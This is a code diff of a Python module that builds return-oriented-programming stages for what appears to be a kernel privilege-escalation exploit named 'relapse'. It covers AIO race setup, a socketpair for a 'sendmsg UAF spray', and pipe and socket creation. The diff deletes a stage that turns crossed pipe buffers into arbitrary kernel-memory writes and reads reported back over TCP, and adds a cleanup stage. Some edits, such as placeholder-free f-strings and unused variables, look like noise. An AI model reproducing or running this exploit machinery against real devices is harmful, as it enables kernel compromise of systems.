@@ -7,8 +7,7 @@ This module is a mixin: RelapseStageMixin is inherited by RelapseOrchestrator
 in relapse.py, which provides __init__, _new_rop, _reload_dest, etc.
 """
 import struct
-
-from rop import AF_UNIX, AIO_REQ_SIZE, SOCK_STREAM
+from rop import AIO_REQ_SIZE, AF_UNIX, SOCK_STREAM
 
 
 class RelapseStageMixin:
@@ -240,7 +239,7 @@ class RelapseStageMixin:
     # ── AIO setup stages ────────────────────────────────────────────
 
     def stage_get_affinity(self):
-        print('[relapse] Stage: get_affinity')
+        print(f'[relapse] Stage: get_affinity')
         r = self._new_rop()
         self._diag_marker(r, b'S:GET_AF')
         S = self.SCRATCH
@@ -328,7 +327,7 @@ class RelapseStageMixin:
     # ── Race stages ─────────────────────────────────────────────────
 
     def stage_race_load(self, group_ids_data, group_count, target1_rva, target2_rva):
-        print('[relapse] Stage: race_load')
+        print(f'[relapse] Stage: race_load')
         r = self._new_rop()
         self._diag_marker(r, b'S:RACE_L')
         S = self.SCRATCH
@@ -339,6 +338,7 @@ class RelapseStageMixin:
         template = S + 0x1F30
         req_size = AIO_REQ_SIZE
         n_reqs = t['requests']
+        LOAD = r._lc(r.fw.lc['load_rdi'])
         for i in range(group_count):
             gid = struct.unpack_from('<I', group_ids_data, i * 4)[0]
             r.pop_rax(gid)
@@ -559,7 +559,7 @@ class RelapseStageMixin:
 
     def stage_unpin_cpu(self):
         """Restore normal scheduling: all cores, no rtprio."""
-        print('[relapse] Stage: unpin_cpu')
+        print(f'[relapse] Stage: unpin_cpu')
         r = self._new_rop()
         self._diag_marker(r, b'S:UNPIN_')
         S = self.SCRATCH
@@ -579,6 +579,7 @@ class RelapseStageMixin:
 
         SYS_RTPRIO_THREAD = 0x1D2
         RTP_SET = 1
+        RTP_PRIO_NORMAL = 0
         rtprio_buf = S + 0xA20
         r.pop_rax(0)
         r.pop_rdi(rtprio_buf); r.store()
@@ -593,7 +594,7 @@ class RelapseStageMixin:
     def stage_setup_spray_socket(self):
         """Create a socketpair for the sendmsg UAF spray.
         Returns 8B: [spray_fd0(4), spray_fd1(4)]."""
-        print('[relapse] Stage: setup_spray_socket')
+        print(f'[relapse] Stage: setup_spray_socket')
         r = self._new_rop()
         self._diag_marker(r, b'S:SPRAYS')
         S = self.SCRATCH
@@ -620,6 +621,7 @@ class RelapseStageMixin:
         r = self._new_rop()
         self._diag_marker(r, b'S:RFSP__')
         S = self.SCRATCH
+        t = self.tune
         group_ids_addr = S + 0x1200
         states_buf = S + 0x1400
 
@@ -1075,8 +1077,6 @@ class RelapseStageMixin:
         r.pop_rdx(8)
         r.pop_rsi(CONN_FD)
         r.call_n(r.fw.sn['plt_memcpy'])
-        ready_slot = r.tcp_send(4)
-        r.set(ready_slot, S + 0x1F00)
         r.align()
         r.set_r8(0)
         r.pop_rax(0x1D)
@@ -1095,7 +1095,7 @@ class RelapseStageMixin:
 
     def stage_socket_ipv6_pair(self):
         """Create two AF_INET6 SOCK_DGRAM sockets. Returns 8B: [fd0(4), fd1(4)]."""
-        print('[relapse] Stage: socket_ipv6_pair')
+        print(f'[relapse] Stage: socket_ipv6_pair')
         r = self._new_rop()
         self._diag_marker(r, b'S:SOCKET')
         S = self.SCRATCH
@@ -1177,7 +1177,7 @@ class RelapseStageMixin:
 
     def stage_create_single_pipe(self):
         """Create one blocking pipe pair. Returns 8B: [rd(4), wr(4)]."""
-        print('[relapse] Stage: create_single_pipe')
+        print(f'[relapse] Stage: create_single_pipe')
         r = self._new_rop()
         self._diag_marker(r, b'S:CREATE')
         S = self.SCRATCH
@@ -1401,89 +1401,6 @@ class RelapseStageMixin:
                        conn_fd_loc=self.CONN_FD_LOC)
         return r.build(auto_ending=False)
 
-    def stage_pipe_kw32_batch(self, writes, pipe_fds, verify_addr=0):
-        """Write multiple (addr, u32_value) pairs via crossed pipe R/W.
-        pipe_fds = (master_rd, master_wr, victim_rd, victim_wr).
-        If verify_addr is set, reads 8 bytes from it after all writes
-        and sends the result back (8B) for verification.
-        Otherwise sends a 4-byte zero ack."""
-        mrd, mwr, _vrd, vwr = pipe_fds
-        print(f'[relapse] Stage: pipe_kw32_batch ({len(writes)} writes)')
-        r = self._new_rop()
-        self._diag_marker(r, b'S:PKW32B')
-        S = self.SCRATCH
-        PIPEBUF = S + 0x1A00   # 24 bytes for pipebuf struct
-        VALSLOT = S + 0x1A18   # 4 bytes for the write value
-
-        for addr, val in writes:
-            # Build pipebuf: {cnt=4, in=0, out=0, size=0x4000, buffer=addr}
-            r.pop_rax(4)
-            r.pop_rdi(PIPEBUF); r.store()         # cnt = 4
-            r.pop_rax(0)
-            r.pop_rdi(PIPEBUF + 4); r.store()     # in = 0
-            r.pop_rdi(PIPEBUF + 8); r.store()     # out = 0
-            r.pop_rax(0x4000)
-            r.pop_rdi(PIPEBUF + 12); r.store()    # size = 0x4000
-            r.pop_rax(addr & 0xFFFFFFFF)
-            r.pop_rdi(PIPEBUF + 16); r.store()    # buffer lo
-            r.pop_rax((addr >> 32) & 0xFFFFFFFF)
-            r.pop_rdi(PIPEBUF + 20); r.store()    # buffer hi
-
-            # flush: write(master_wr, pipebuf, 24)
-            r.align()
-            r.set_args(mwr, PIPEBUF, 24)
-            r.call_lk('write')
-
-            # flush: read(master_rd, pipebuf, 24)
-            r.align()
-            r.set_args(mrd, PIPEBUF, 24)
-            r.call_lk('read')
-
-            # Store value, write(victim_wr, &value, 4)
-            r.pop_rax(val & 0xFFFFFFFF)
-            r.pop_rdi(VALSLOT); r.store()
-            r.align()
-            r.set_args(vwr, VALSLOT, 4)
-            r.call_lk('write')
-
-        if verify_addr:
-            # Read 8 bytes from verify_addr via pipe
-            r.pop_rax(8)
-            r.pop_rdi(PIPEBUF); r.store()
-            r.pop_rax(0)
-            r.pop_rdi(PIPEBUF + 4); r.store()
-            r.pop_rdi(PIPEBUF + 8); r.store()
-            r.pop_rax(0x4000)
-            r.pop_rdi(PIPEBUF + 12); r.store()
-            r.pop_rax(verify_addr & 0xFFFFFFFF)
-            r.pop_rdi(PIPEBUF + 16); r.store()
-            r.pop_rax((verify_addr >> 32) & 0xFFFFFFFF)
-            r.pop_rdi(PIPEBUF + 20); r.store()
-
-            vrd = pipe_fds[2]
-            r.align()
-            r.set_args(mwr, PIPEBUF, 24)
-            r.call_lk('write')
-            r.align()
-            r.set_args(mrd, PIPEBUF, 24)
-            r.call_lk('read')
-            r.align()
-            r.set_args(vrd, VALSLOT, 8)
-            r.call_lk('read')
-
-            buf_slot = r.tcp_send(8)
-            r.set(buf_slot, VALSLOT)
-        else:
-            # Just send 4 bytes ack
-            r.pop_rax(0)
-            r.pop_rdi(VALSLOT); r.store()
-            buf_slot = r.tcp_send(4)
-            r.set(buf_slot, VALSLOT)
-
-        r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE,
-                       conn_fd_loc=self.CONN_FD_LOC)
-        return r.build(auto_ending=False)
-
     def stage_kexp_join(self, pthread_handle):
         """Call pthread_join on the kexp thread. Returns 8B: [join_rv(8)]."""
         print(f'[relapse] Stage: kexp_join (handle=0x{pthread_handle:x})')
@@ -1512,6 +1429,45 @@ class RelapseStageMixin:
         r.set(buf_slot, result)
         r.reload_loop(self._reload_dest(), size=self.RELOAD_SIZE,
                        conn_fd_loc=self.CONN_FD_LOC)
+        return r.build(auto_ending=False)
+
+    def stage_done(self, msg='RELAPSE DONE', halt=False):
+        """Send notification + TCP ack, close TCP, then park or exit.
+        halt=False: exit thread cleanly (frees thread back to system).
+        halt=True:  park thread forever (safer if exit crashes)."""
+        r = self._new_rop()
+        self._diag_marker(r, b'S:DONE__')
+        S = self.SCRATCH
+        LOAD = r._lc(r.fw.lc['load_rdi'])
+
+        r.align()
+        m0 = r.pos() + 8
+        r.pop_rdi(0)
+        r.call_n(r.fw.sn['sendnotif'])
+
+        r.pop_rax(0x444F4E45)  # 'DONE'
+        r.pop_rdi(S + 0x1F00); r.store()
+        buf_slot = r.tcp_send(4)
+        r.set(buf_slot, S + 0x1F00)
+
+        r.pop_rdi(self.CONN_FD_LOC)
+        r.qw(LOAD)
+        close_slot = r.pos() + 8
+        r.pop_rdi(0); r.store()
+        r.align()
+        r.set(close_slot, r.addr(r.pos() + 8))
+        r.pop_rdi(0)
+        r.call_lk('close')
+
+        r.repair_net_state()
+
+        if halt:
+            r.halt()
+        else:
+            r.exit_thread()
+
+        msg_off = r.place(msg.encode() + b'\x00')
+        r.set(m0, r.addr(msg_off))
         return r.build(auto_ending=False)
 
     def stage_diag(self, test_name='ping'):
